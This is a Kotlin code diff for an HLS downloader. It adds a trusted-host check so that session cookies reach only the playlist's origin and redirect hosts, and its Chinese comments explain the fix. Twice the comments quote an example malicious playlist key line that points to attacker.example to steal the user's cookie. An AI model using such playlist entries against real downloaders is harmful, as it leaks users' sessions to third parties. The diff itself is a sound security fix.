@@ -99,6 +99,19 @@ class HlsDownloader(
     private var effectiveReferer: String? = referer
 
     /**
+     * 允许接收**会话 Cookie** 的主机（P1-07）。
+     *
+     * 播放列表是不可信输入：分片 / 密钥 / 独立音轨的 URI 都能写成任意绝对 URL。
+     * 此前 `newConnection` 对每条请求都无条件设置 Cookie，一个
+     * `#EXT-X-KEY:URI="https://attacker.example/key"` 就能把用户会话送出去。
+     *
+     * 可信集合只包括：任务原始播放列表的 host，以及我们主动跟随重定向后的最终 host。
+     * `Referer` / `Origin` 是调用方显式给出的防盗链头（跨域 CDN 必须携带），不在此处限制。
+     */
+    @Volatile
+    private var credentialHosts: Set<String> = emptySet()
+
+    /**
      * 下载 [playlistUrl] 的全部分片到 [outputDir]。
      *
      * @param onConnection 连接登记回调：`(key, 连接)` 表示打开，`(key, null)` 表示关闭。
@@ -118,7 +131,11 @@ class HlsDownloader(
         onBytes: (Long) -> Unit = {},
     ): HlsDownloadResult = withContext(Dispatchers.IO) {
         val tracker = ConnectionTracker(onConnection)
+        // P1-07：先钉死可信主机，再发第一条请求。原始 URL 本身在集合内；
+        // 主动跟随重定向后的最终地址在 loadMedia 返回后追加（见下）。
+        credentialHosts = setOfNotNull(hostOf(playlistUrl))
         val loaded = loadMedia(playlistUrl, tracker)
+        hostOf(loaded.finalUrl)?.let { credentialHosts = credentialHosts + it }
         // 播放列表可能重定向：只有「Referer 本来就是播放列表自己」时才跟随改写成最终地址。
         // 页面 Referer 是跨域 CDN 认的身份（下载防盗链校验它），不能被播放列表地址顶掉。
         if (referer == null || referer == playlistUrl) {
@@ -623,13 +640,39 @@ class HlsDownloader(
      *
      * 带 `Cookie` 时不交给 JDK 自动跟随：`instanceFollowRedirects` 会复制请求头，
      * 302 跨域时会把会话送到第三方域（v7-P2-2）。自己跟随才能在 host 变化时摘掉 Cookie。
+     *
+     * P1-07：还要先看**目标主机**是否可信。此前只要任务带了 Cookie，连播放列表里
+     * 写死的 `#EXT-X-KEY:URI="https://attacker.example/key"` 也会收到会话 —— 首次请求
+     * 就是敞口，v7-P2-2 只堵了重定向那条路。可信主机由 [credentialHosts] 决定。
      */
-    private fun newConnection(url: String): HttpURLConnection =
-        if (cookie.isNullOrBlank()) {
+    private fun newConnection(url: String): HttpURLConnection {
+        val host = hostOf(url)
+        return if (cookie.isNullOrBlank() || host == null || host !in credentialHosts) {
             rawConnection(url, cookie = null, followRedirects = true)
         } else {
             followRedirectsKeepingCookie(url, cookie)
         }
+    }
+
+    /**
+     * 解析来源，格式为 `host:port`（默认端口按协议补全）。
+     *
+     * 只比 host 不够：同一台机器上的另一个端口就是另一个服务，本地服务器与
+     * 攻击者的服务都能是 `127.0.0.1`。解析失败一律返回 null（→ 不带 Cookie）。
+     */
+    private fun hostOf(url: String): String? = runCatching {
+        val uri = URI(encodeUrl(url))
+        val host = uri.host?.lowercase() ?: return@runCatching null
+        val port = if (uri.port >= 0) {
+            uri.port
+        } else {
+            when (uri.scheme?.lowercase()) {
+                "https" -> 443
+                else -> 80
+            }
+        }
+        "$host:$port"
+    }.getOrNull()
 
     private fun rawConnection(url: String, cookie: String?, followRedirects: Boolean): HttpURLConnection {
         val normalized = encodeUrl(url)
